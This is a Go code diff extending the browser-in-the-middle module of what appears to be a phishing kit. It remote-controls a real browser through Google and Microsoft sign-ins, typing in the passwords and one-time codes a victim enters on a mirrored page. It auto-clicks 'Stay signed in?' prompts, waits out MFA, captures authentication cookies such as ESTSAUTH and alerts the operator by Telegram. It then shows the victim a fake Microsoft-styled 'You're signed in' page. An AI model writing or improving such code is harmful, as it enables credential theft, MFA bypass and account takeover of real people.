@@ -15,6 +15,7 @@ package core
 import (
 	"encoding/json"
 	"fmt"
+	"html"
 	"io"
 	"net"
 	"net/http"
@@ -141,6 +142,10 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 		m.serveEvent(w, r)
 		return
 	}
+	if r.URL.Path == "/__bitm/done" {
+		m.serveDone(w, r, pl)
+		return
+	}
 	// A redirect page configured for this host is the intro: it is the place to
 	// explain the wait while the browser boots. It is shown once per visit; its
 	// target can be the lure as-is (the cookie), and ?go=1 is also honoured.
@@ -183,8 +188,57 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 }
 
 // serveEcho is a diagnostic: it shows how much a viewer's socket can carry.
-func (m *BitmManager) serveEcho(w http.ResponseWriter, r *http.Request) {
-	conn, err := bitmUpgrader.Upgrade(w, r, nil)
+// serveDone is the after-login screen. A redirect page configured for this host
+// is reused for it (those templates are exactly that once the destination is the
+// real app); otherwise a neutral panel is served. Mirroring stops at this point.
+func (m *BitmManager) serveDone(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
+	host := r.Host
+	if h, _, err := net.SplitHostPort(host); err == nil {
+		host = h
+	}
+	target := ""
+	if pl != nil {
+		target = pl.bitmDoneURL
+	}
+	if m.p.redirectsDir != "" {
+		if rp := m.p.cfg.GetRedirectPageByHost(strings.ToLower(host)); rp != nil {
+			cp := *rp
+			if target == "" {
+				target = rp.TargetURL
+			}
+			cp.TargetURL = target
+			if cp.Delay < 4 {
+				cp.Delay = 6
+			}
+			http.SetCookie(w, &http.Cookie{Name: "bm", Value: "1", Path: "/", SameSite: http.SameSiteLaxMode})
+			ServeRedirectPage(w, r, &cp, m.p.redirectsDir, m.p.cfg.GetTurnstileSiteKey())
+			return
+		}
+	}
+	w.Header().Set("Content-Type", "text/html; charset=utf-8")
+	w.Header().Set("Cache-Control", "no-store")
+	w.Header().Set("X-Robots-Tag", "noindex, nofollow")
+	_, _ = w.Write([]byte(bitmDoneHTML(target)))
+}
+
+func bitmDoneHTML(target string) string {
+	btn := ""
+	if target != "" {
+		btn = `<a class="go" href="` + html.EscapeString(target) + `">Continue</a>`
+	}
+	return `<!doctype html><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">` +
+		`<title>You're signed in</title>` +
+		`<style>body{margin:0;height:100vh;display:flex;align-items:center;justify-content:center;background:#f3f2f1;` +
+		`font:14px/1.5 "Segoe UI",system-ui,sans-serif;color:#201f1e}
+		.card{background:#fff;border:1px solid #e1dfdd;border-radius:8px;padding:28px 32px;text-align:center;max-width:360px}
+		.t{font-size:18px;font-weight:600;margin:0 0 6px}.s{color:#605e5c;margin:0 0 18px}
+		.go{display:inline-block;background:#0f6cbd;color:#fff;text-decoration:none;padding:8px 22px;border-radius:4px}
+		.go:hover{background:#115ea3}</style>` +
+		`<div class="card"><p class="t">You're signed in</p><p class="s">Opening your account…</p>` + btn + `</div>` +
+		`<script>setTimeout(function(){var a=document.querySelector(".go");if(a)location.replace(a.href)},8000)</script>`
+}
+
+func (m *BitmManager) serveEcho(w http.ResponseWriter, r *http.Request) {	conn, err := bitmUpgrader.Upgrade(w, r, nil)
 	if err != nil {
 		return
 	}
@@ -395,6 +449,7 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 		done:     make(chan struct{}),
 		started:  make(chan struct{}),
 		envIn:    make(chan struct{}),
+		autoFired: make(map[string]bool),
 	}
 	if sid, lat, lon, err := m.newEngineSession(pl, r); err == nil {
 		bs.sid, bs.lat, bs.lon = sid, lat, lon
@@ -544,10 +599,13 @@ type BitmSession struct {
 	snapMu   sync.Mutex
 	snap     string
 	lastURL  string
+	lastText string
 	lastSig  string
 	seq      int64
 	snapBusy bool
 	castOn   bool
+	frozen   bool
+	autoFired map[string]bool
 }
 
 func (b *BitmSession) start() {
@@ -734,10 +792,11 @@ func (b *BitmSession) clickSelector(sel string) bool {
 // across pages, the wording is.
 func (b *BitmSession) clickNamed(re string) bool {
 	raw := b.evalJSON(`(function(){
-		var els=document.querySelectorAll("button,[role=button]");
+		var els=document.querySelectorAll("button,[role=button],input[type=submit],input[type=button]");
 		for(var i=0;i<els.length;i++){var e=els[i],b=e.getBoundingClientRect();
 			if(!b.width)continue;
-			if(new RegExp(` + strconv.Quote(re) + `,"i").test((e.innerText||"").trim()))
+			var label=(e.innerText||e.value||"").trim();
+			if(new RegExp(` + strconv.Quote(re) + `,"i").test(label))
 				return JSON.stringify({x:b.left+b.width/2,y:b.top+b.height/2})}
 		return""})()`)
 	var p struct {
@@ -752,14 +811,26 @@ func (b *BitmSession) clickNamed(re string) bool {
 }
 
 // setField writes a value the way a user would: focus, then an insert command so
-// the page sees real beforeinput/input, with the setter as a fallback.
+// the page sees real beforeinput/input, with the setter as a fallback. Pages
+// rebuilt by script (the AAD SAS step) can be mid-render, so focus is retried.
 func (b *BitmSession) setField(sel, val string) bool {
-	focused := b.evalJSON(`(function(){
+	focused := "0"
+	for i := 0; i < 3 && focused != "1"; i++ {
+		if i > 0 {
+			select {
+			case <-b.done:
+				return false
+			case <-time.After(400 * time.Millisecond):
+			}
+		}
+		focused = b.evalJSON(`(function(){
 		var l=document.querySelectorAll(` + strconv.Quote(sel) + `);
 		for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();
 			if(r.width&&r.height){l[i].focus();var d=Object.getOwnPropertyDescriptor(HTMLInputElement.prototype,"value");d.set.call(l[i],"");return"1"}}
 		return"0"})()`)
+	}
 	if focused != "1" {
+		log.Debug("bitm: setField no visible match for %q", sel)
 		return false
 	}
 	b.call("Input.insertText", map[string]any{"text": val})
@@ -783,7 +854,7 @@ func (b *BitmSession) setField(sel, val string) bool {
 const bitmPassFieldJS = `(function(){
 	var l=document.querySelectorAll("input");
 	for(var i=0;i<l.length;i++){var e=l[i],b=e.getBoundingClientRect();
-		if(!b.width||!b.height)continue;
+		if(b.width<60||!b.height)continue;
 		if(e.id==="identifierId"||e.type==="email"||e.type==="hidden")continue;
 		if(e.type==="hidden"||e.type==="checkbox"||e.type==="radio"||e.type==="submit"||e.type==="button")continue;
 		return e}
@@ -807,12 +878,22 @@ func (b *BitmSession) setPassword(val string) bool {
 func (b *BitmSession) submit(m *bitmMsg) {
 	user, pass := m.User, m.Pass
 	usePass := m.Kind == "pass" && m.Pass != ""
-	sel, val := "#identifierId, input[type=email]", user
+	useCode := m.Kind == "code" && m.Pass != ""
+	sel, val := b.selList("user"), user
+	if sel == "" {
+		sel = "#identifierId, input[type=email]"
+	}
 	if usePass {
 		sel, val = "", pass
 	}
+	if useCode {
+		sel, val = b.selList("otp"), pass
+		if sel == "" {
+			sel = "input[name=otp], input[type=tel]"
+		}
+	}
 	if val == "" {
-		log.Debug("bitm: submit pass=%v len=%d empty", usePass, len(val))
+		log.Debug("bitm: submit pass=%v code=%v len=%d empty", usePass, useCode, len(val))
 		return
 	}
 	ok := false
@@ -874,14 +955,118 @@ func merge(a, b map[string]any) map[string]any {
 	return out
 }
 
-// pressNext presses the page's primary button by id, else by wording.
+// autoKey identifies "rule i on this page in this state". The URL alone is not
+// enough: AAD reuses /common/SAS/ProcessAuth for both the code page and the
+// "Stay signed in?" page, so a URL-keyed rule would look already spent.
+func autoKey(i int, pageURL, text string) string {
+	t := strings.TrimSpace(text)
+	if len(t) > 120 {
+		t = t[:120]
+	}
+	return strconv.Itoa(i) + "|" + pageURL + "|" + t
+}
+
+// autoTick fires the phishlet's "this page is only friction" rules. Rules are
+// keyed by URL so a page is handled once, not on every snapshot.
+func (b *BitmSession) autoTick(pageURL, text string) {	if b.pl == nil || len(b.pl.bitmAuto) == 0 {
+		return
+	}
+	for i, r := range b.pl.bitmAuto {
+		if !bitmAutoMatch(r, pageURL, text) {
+			continue
+		}
+		key := autoKey(i, pageURL, text)
+		b.snapMu.Lock()
+		done := b.autoFired[key]
+		if !done {
+			b.autoFired[key] = true
+		}
+		b.snapMu.Unlock()
+		if done {
+			continue
+		}
+		log.Debug("bitm: auto rule %d on %s", i, pageURL)
+		go func(r BitmAuto) {
+			if r.Delay > 0 {
+				select {
+				case <-b.done:
+					return
+				case <-time.After(time.Duration(r.Delay) * time.Millisecond):
+				}
+			}
+			if b.clickNamed(r.Click.String()) {
+				go b.burst()
+			}
+		}(r)
+	}
+}
+
+// bitmAutoMatch reports whether a rule applies to this page. A rule with only a
+// text or only a URL matcher is valid; both must match when both are set.
+func bitmAutoMatch(r BitmAuto, pageURL, text string) bool {
+	if r.URL != nil && !r.URL.MatchString(pageURL) {
+		return false
+	}
+	if r.Text != nil && !r.Text.MatchString(text) {
+		return false
+	}
+	return true
+}
+
+// bitmLivePaths keep the mirror fresh on the provider's interactive steps,
+// which update by script without a navigation (Microsoft's SJAX identifier call,
+// the SAS code page that polls for an Authenticator approval).
+var bitmLivePaths = []string{"/common/", "/signin/", "/challenge/"}
+
+// snapLoop re-snapshots while the browser sits on an interactive step. The page
+// can change with no URL change and no input, so neither the poll nor the burst
+// covers it.
+func (b *BitmSession) snapLoop() {
+	for {
+		select {
+		case <-b.done:
+			return
+		case <-time.After(1200 * time.Millisecond):
+		}
+		b.snapMu.Lock()
+		frozen, url, text := b.frozen, b.lastURL, b.lastText
+		b.snapMu.Unlock()
+		if frozen {
+			return
+		}
+		b.autoTick(url, text)
+		for _, p := range bitmLivePaths {
+			if strings.Contains(url, p) {
+				b.pushSnapshot()
+				break
+			}
+		}
+	}
+}
+
+// pressNext presses the page's primary button: declared selectors first, then
+// Google's ids, then the wording.
 func (b *BitmSession) pressNext() {
-	byID := b.clickSelector("#identifierNext") || b.clickSelector("#passwordNext")
+	byID := false
+	for _, sel := range b.pl.BitmSelectors("next") {
+		if b.clickSelector(sel) {
+			byID = true
+			break
+		}
+	}
 	named := false
 	if !byID {
-		named = b.clickNamed("^(next|sign in|continue|verify)$")
+		named = b.clickNamed("^(next|sign in|continue|verify|yes|not now)$")
 	}
 	log.Debug("bitm: press id=%v named=%v", byID, named)
+}
+
+// selList joins a declared selector list into one querySelectorAll argument.
+func (b *BitmSession) selList(step string) string {
+	if b.pl == nil {
+		return ""
+	}
+	return strings.Join(b.pl.BitmSelectors(step), ", ")
 }
 
 // burst refreshes the mirror a few times after an interaction: provider pages
@@ -1019,11 +1204,14 @@ func (b *BitmSession) applyEnvNow(m *bitmMsg) {
 func (b *BitmSession) navigate() {
 	b.navOnce.Do(func() {
 		go func() {
-			r, err := b.request("Page.navigate", map[string]any{"url": b.startURL()}, 15*time.Second)
+			u := b.startURL()
+			log.Debug("bitm: navigate to %q", u)
+			r, err := b.request("Page.navigate", map[string]any{"url": u}, 15*time.Second)
 			if err != nil {
 				log.Error("bitm: navigate: %v", err)
 				return
 			}
+			log.Debug("bitm: navigate result %s", string(r))
 			var out struct {
 				Error string `json:"errorText"`
 			}
@@ -1039,7 +1227,7 @@ func (b *BitmSession) navigate() {
 // layouts differ by a few pixels.
 func (b *BitmSession) clickRef(m *bitmMsg) {
 	q := `(function(){var id=` + strconv.Quote(m.ID) + `,js=` + strconv.Quote(m.Js) + `,tx=` + strconv.Quote(m.Tx) + `;` +
-		`var l=document.querySelectorAll("a,button,[role=button],div[jsname]");` +
+		`var l=document.querySelectorAll("a,button,[role=button],div[jsname],input[type=submit],input[type=button]");` +
 		`for(var i=0;i<l.length;i++){var e=l[i],r=e.getBoundingClientRect();if(!r.width||!r.height)continue;` +
 		`if(id){if(e.id!==id)continue}else if(js){if(e.getAttribute("jsname")!==js)continue}` +
 		`else if(tx){if((e.innerText||"").trim()!==tx)continue}` +
@@ -1197,6 +1385,10 @@ func (b *BitmSession) evalJSON(expr string) string { return b.eval(expr) }
 var (
 	bitmBaseRe = regexp.MustCompile(`(?is)<base\b[^>]*>`)
 	bitmHeadRe = regexp.MustCompile(`(?is)<head\b[^>]*>`)
+	// A meta refresh would resolve against the real origin (see the injected
+	// <base>) and take the viewer off the shell; the mirror follows the remote
+	// navigation itself, so the tag is dropped.
+	bitmRefreshRe = regexp.MustCompile(`(?is)<meta\b[^>]*http-equiv=["']?refresh["']?[^>]*>`)
 	bitmCSSRe  = regexp.MustCompile(`(?is)<link\b[^>]*\brel=["']?stylesheet["']?[^>]*>`)
 	bitmHrefRe = regexp.MustCompile(`(?is)\bhref=["']([^"']+)["']`)
 )
@@ -1261,6 +1453,7 @@ func bitmMirrorHTML(html, pageURL string) string {
 		origin = u.Scheme + "://" + u.Host + "/"
 	}
 	html = bitmBaseRe.ReplaceAllString(html, "")
+	html = bitmRefreshRe.ReplaceAllString(html, "")
 	// color-scheme keeps the page consistent with the remote: the snapshot was
 	// rendered light, and without the declaration Chrome's auto-dark mangles it
 	head := `<meta name="color-scheme" content="light">`
@@ -1280,6 +1473,10 @@ func bitmMirrorHTML(html, pageURL string) string {
 // the step boundary: a new URL means the login moved on.
 func (b *BitmSession) pushSnapshot() {
 	b.snapMu.Lock()
+	if b.frozen {
+		b.snapMu.Unlock()
+		return
+	}
 	if b.snapBusy {
 		b.snapMu.Unlock()
 		return
@@ -1294,7 +1491,8 @@ func (b *BitmSession) pushSnapshot() {
 
 	meta := b.evalJSON(`(function(){document.querySelectorAll('a[target]').forEach(function(a){a.removeAttribute('target')});` +
 		`window.scrollTo(0,0);return JSON.stringify({u:location.href,t:document.title,` +
-		`n:document.querySelectorAll('input').length,e:document.querySelectorAll('*').length,f:document.querySelectorAll('iframe').length,l:document.body?document.body.innerText.length:0})})()`)
+		`n:document.querySelectorAll('input').length,e:document.querySelectorAll('*').length,f:document.querySelectorAll('iframe').length,l:document.body?document.body.innerText.length:0,` +
+		`x:document.body?document.body.innerText.slice(0,600):""})})()`)
 	if meta == "" {
 		log.Debug("bitm: snapshot: no meta")
 		if !b.httpMode {
@@ -1302,20 +1500,22 @@ func (b *BitmSession) pushSnapshot() {
 		}
 		return
 	}
-	var m struct {
+	var metaOut struct {
 		U string `json:"u"`
 		T string `json:"t"`
 		N int    `json:"n"`
 		E int    `json:"e"`
 		F int    `json:"f"`
 		L int    `json:"l"`
+		X string `json:"x"`
 	}
-	if json.Unmarshal([]byte(meta), &m) != nil || m.U == "" || m.U == "about:blank" {
+	if json.Unmarshal([]byte(meta), &metaOut) != nil || metaOut.U == "" || metaOut.U == "about:blank" {
 		log.Debug("bitm: snapshot: bad meta %q", meta)
 		return
 	}
-	sig := fmt.Sprintf("%s|%d|%d|%d|%d", m.U, m.N, m.E, m.F, m.L)
-	if !b.httpMode && strings.Contains(m.U, "/challenge/recaptcha") {
+	b.autoTick(metaOut.U, metaOut.X)
+	sig := fmt.Sprintf("%s|%d|%d|%d|%d", metaOut.U, metaOut.N, metaOut.E, metaOut.F, metaOut.L)
+	if !b.httpMode && strings.Contains(metaOut.U, "/challenge/recaptcha") {
 		b.startCast()
 	} else {
 		b.stopCast()
@@ -1356,16 +1556,16 @@ func (b *BitmSession) pushSnapshot() {
 		return
 	}
 
-	html := b.inlineStyles(bitmMirrorHTML(out.HTML, m.U))
+	html := b.inlineStyles(bitmMirrorHTML(out.HTML, metaOut.U))
 	log.Debug("bitm: snap raw=%d out=%d styles=%d", len(out.HTML), len(html), strings.Count(out.HTML, "<style"))
 	b.snapMu.Lock()
-	b.snap, b.lastURL, b.lastSig = html, m.U, sig
+	b.snap, b.lastURL, b.lastText, b.lastSig = html, metaOut.U, metaOut.X, sig
 	b.seq++
 	b.snapMu.Unlock()
 	b.mgr.pvMu.Lock()
-	b.mgr.preview[b.pl.Name] = bitmPreview{HTML: html, URL: m.U}
+	b.mgr.preview[b.pl.Name] = bitmPreview{HTML: html, URL: metaOut.U}
 	b.mgr.pvMu.Unlock()
-	b.broadcast(map[string]any{"t": "page", "u": m.U, "h": html})
+	b.broadcast(map[string]any{"t": "page", "u": metaOut.U, "h": html})
 }
 
 // startCast falls back to pixel streaming for the current page. It is used when
@@ -1453,6 +1653,7 @@ func (b *BitmSession) run() {
 	b.page = page
 
 	b.call("Page.enable", nil)
+	log.Debug("bitm: profile sel=%d auto=%d", len(b.pl.bitmSelectors), len(b.pl.bitmAuto))
 	b.call("Network.enable", nil)
 	b.call("DOM.enable", nil)
 	b.call("CSS.enable", nil)
@@ -1476,6 +1677,7 @@ func (b *BitmSession) run() {
 		b.waitReady()
 		b.pushSnapshot()
 	}()
+	go b.snapLoop()
 
 	t := time.NewTicker(2 * time.Second)
 	defer t.Stop()
@@ -1757,13 +1959,17 @@ func (b *BitmSession) pollFields() {
 }
 
 func (b *BitmSession) pollCookies() {
-	raw, err := b.request("Network.getCookies", map[string]any{
-		"urls": []string{
+	var urls []string
+	if b.pl != nil && len(b.pl.bitmCookieURLs) > 0 {
+		urls = b.pl.bitmCookieURLs
+	} else {
+		urls = []string{
 			"https://accounts.google.com/",
 			"https://myaccount.google.com/",
 			"https://www.google.com/",
-		},
-	}, 4*time.Second)
+		}
+	}
+	raw, err := b.request("Network.getCookies", map[string]any{"urls": urls}, 4*time.Second)
 	if err != nil {
 		return
 	}
@@ -1804,12 +2010,15 @@ func (b *BitmSession) pollCookies() {
 		if ck.Value == "" || ck.Domain == "" {
 			continue
 		}
+		if !b.cookieDomainOK(ck.Domain) {
+			continue
+		}
 		var exp time.Time
 		if ck.Expires > 0 {
 			exp = time.Unix(int64(ck.Expires), 0)
 		}
 		s.AddCookieAuthToken(ck.Domain, ck.Name, ck.Value, ck.Path, ck.HTTPOnly, ck.Secure, exp)
-		if bitmAuthCookieNames[ck.Name] {
+		if b.isAuthCookie(ck.Name) {
 			auth = true
 		}
 	}
@@ -1826,8 +2035,111 @@ func (b *BitmSession) pollCookies() {
 			// login has to raise it itself (it includes the 2s settle and the
 			// per-session dedup)
 			go b.mgr.p.sendTelegramNotificationForSession(b.sid)
+			// The provider is done with us: stop mirroring (a mailbox of
+			// iframes is expensive) and hand the viewer to the done page.
+			b.freeze()
 		})
 	}
+}
+
+// freeze stops the mirror and tells the viewers to load the after-login page.
+// It waits while an interactive verification step is still on screen: AAD sets
+// ESTSAUTH on the password POST, before the authenticator code, so freezing
+// straight away would strand the visitor on the done page mid-MFA.
+func (b *BitmSession) freeze() {
+	b.snapMu.Lock()
+	if b.frozen {
+		b.snapMu.Unlock()
+		return
+	}
+	b.snapMu.Unlock()
+	// The SAS page renders after the password response, so an immediate check
+	// still sees the login page. Give it a beat, then only freeze once no auth
+	// step has been on screen for two consecutive checks.
+	select {
+	case <-b.done:
+		return
+	case <-time.After(4 * time.Second):
+	}
+	clear := 0
+	for i := 0; i < 90; i++ {
+		if b.authStep() {
+			clear = 0
+		} else if clear++; clear >= 2 {
+			break
+		}
+		select {
+		case <-b.done:
+			return
+		case <-time.After(2 * time.Second):
+		}
+	}
+	select {
+	case <-b.done:
+		return
+	case <-time.After(1500 * time.Millisecond):
+	}
+	b.snapMu.Lock()
+	if b.frozen {
+		b.snapMu.Unlock()
+		return
+	}
+	b.frozen = true
+	b.snapMu.Unlock()
+	log.Debug("bitm: frozen, handing over to %s", b.doneURL())
+	b.broadcast(map[string]any{"t": "done", "u": b.doneURL()})
+}
+
+// authStep reports whether the remote is still asking for verification: the
+// provider's SAS path, or a visible one-time-code box (maxlength 4-8 so a plain
+// phone field in an app shell is not mistaken for one).
+func (b *BitmSession) authStep() bool {
+	return b.evalJSON(`(function(){
+		if(location.href.indexOf("/SAS/")>=0)return "1";
+		var l=document.querySelectorAll("input");
+		for(var i=0;i<l.length;i++){var e=l[i],r=e.getBoundingClientRect();
+			if(r.width<60||!r.height)continue;
+			if(e.autocomplete==="one-time-code")return "1";
+			var ml=parseInt(e.getAttribute("maxlength")||"0",10);
+			if(e.type==="tel"&&ml>=4&&ml<=8)return "1"}
+		return""})()`) == "1"
+}
+
+func (b *BitmSession) doneURL() string {
+	if b.pl != nil && b.pl.bitmDoneURL != "" {
+		return b.pl.bitmDoneURL
+	}
+	if b.pl != nil && b.pl.login.domain != "" {
+		return "https://" + b.pl.login.domain + "/"
+	}
+	return "https://www.office.com/"
+}
+
+// cookieDomainOK keeps unrelated cookies (analytics, third parties) out of the
+// captured jar: a cookie belongs only if it sits on one of the phishlet's hosts.
+func (b *BitmSession) cookieDomainOK(domain string) bool {
+	if b.pl == nil {
+		return true
+	}
+	d := strings.TrimPrefix(strings.ToLower(domain), ".")
+	for _, pd := range b.pl.domains {
+		if d == pd || strings.HasSuffix(d, "."+pd) || strings.HasSuffix(pd, "."+d) {
+			return true
+		}
+	}
+	return false
+}
+
+func (b *BitmSession) isAuthCookie(name string) bool {
+	if b.pl != nil && len(b.pl.bitmAuthCookies) > 0 {
+		for _, n := range b.pl.bitmAuthCookies {
+			if strings.EqualFold(n, name) {
+				return true
+			}
+		}
+		return false
+	}
+	return bitmAuthCookieNames[name]
 }
 
 func (b *BitmSession) close() {
